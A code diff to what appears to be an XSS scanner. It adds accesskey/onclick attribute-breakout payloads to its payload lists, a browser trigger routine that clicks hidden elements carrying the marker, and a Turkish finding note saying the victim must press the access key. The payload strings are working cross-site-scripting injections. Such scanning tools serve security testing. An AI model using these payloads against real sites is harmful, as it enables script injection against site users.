@@ -159,6 +159,8 @@ def _payloads_for(context: str, m: str) -> list[str]:
         '" style=content-visibility:auto oncontentvisibilityautostatechange=%s x="' % a2,
         "' style=content-visibility:auto oncontentvisibilityautostatechange=%s x='" % a2,
         '" autofocus onfocus=%s x="' % a2,
+        '" accesskey=x onclick=%s x="' % a2,
+        "' accesskey=x onclick=%s x='" % a2,
     ]
     event_handler = [
         "'-%s-'" % a2,
@@ -177,6 +179,7 @@ def _payloads_for(context: str, m: str) -> list[str]:
         " onmouseover=%s " % a,
         " autofocus onfocus=%s " % a,
         " src=x onerror=%s " % a,
+        " accesskey=x onclick=%s " % a2,
     ]
     script = [
         "';%s//" % a,
@@ -485,7 +488,15 @@ _TRIGGER_JS = r"""
     let els;
     try { els = Array.from(root.querySelectorAll('*')); } catch(e){ return; }
     for (const el of els) {
-      if (!reachable(el)) { try { if (el.shadowRoot) visit(el.shadowRoot); } catch(e){} continue; }
+      if (!reachable(el)) {
+        try {
+          if (mk && el.hasAttribute && el.hasAttribute('accesskey')
+              && (el.getAttribute('onclick') || '').indexOf(mk) >= 0
+              && typeof el.click === 'function') el.click();
+        } catch(e){}
+        try { if (el.shadowRoot) visit(el.shadowRoot); } catch(e){}
+        continue;
+      }
       try { if (el.tagName === 'DETAILS') el.open = true; } catch(e){}
       try { if (el.hasAttribute && el.hasAttribute('hidden')) el.removeAttribute('hidden'); } catch(e){}
       const dn = denied(el);
@@ -1492,6 +1503,10 @@ class Engine:
             f["how"] = "browser-execution-interaction"
             f["severity"] = "high"
             f["note"] = "kullanici etkilesimi gerekir (gorunur elemanda hover/click/focus)"
+            if "accesskey=" in (payload or ""):
+                f["note"] = ("gorunmeyen elemana erisim tusu ve onclick yazildi; kurbanin "
+                             "erisim tusuna basmasi gerekir (Windows/Linux Chrome: Alt+X, "
+                             "Mac: Ctrl+Option+X)")
         if method == "HEADER" and f.get("stored_after"):
             f["severity"] = "high"
             f["how"] = "stored-header-execution"
